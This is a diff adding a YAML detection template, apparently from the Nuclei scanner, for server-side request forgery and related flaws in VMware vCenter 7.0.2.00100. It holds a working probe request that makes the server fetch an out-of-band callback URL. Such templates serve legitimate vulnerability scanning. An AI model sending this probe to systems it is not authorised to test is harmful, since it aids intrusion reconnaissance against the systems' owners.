@@ -1,0 +1,34 @@
+id: vmware-vcenter-ssrf
+name: VMware vCenter - Server-Side Request Forgery/Local File Inclusion/Cross-Site Scripting
+author: pdteam
+severity: critical
+description: VMware vCenter 7.0.2.00100 is susceptible to multiple vulnerabilities including server-side request forgery, local file inclusion, and cross-site scripting.
+tags:
+- ssrf
+- lfi
+- xss
+- oast
+- vcenter
+- vmware
+- vuln
+- nuclei
+references:
+- https://github.com/l0ggg/VMware_vCenter
+info:
+  cwe-id: CWE-918
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /ui/vcav-bootstrap/rest/vcav-providers/provider-logo?url=https://{{interactsh-url}}
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: interactsh_protocol
+    words:
+    - http
+  - type: word
+    part: interactsh_request
+    words:
+    - 'User-Agent: Java'
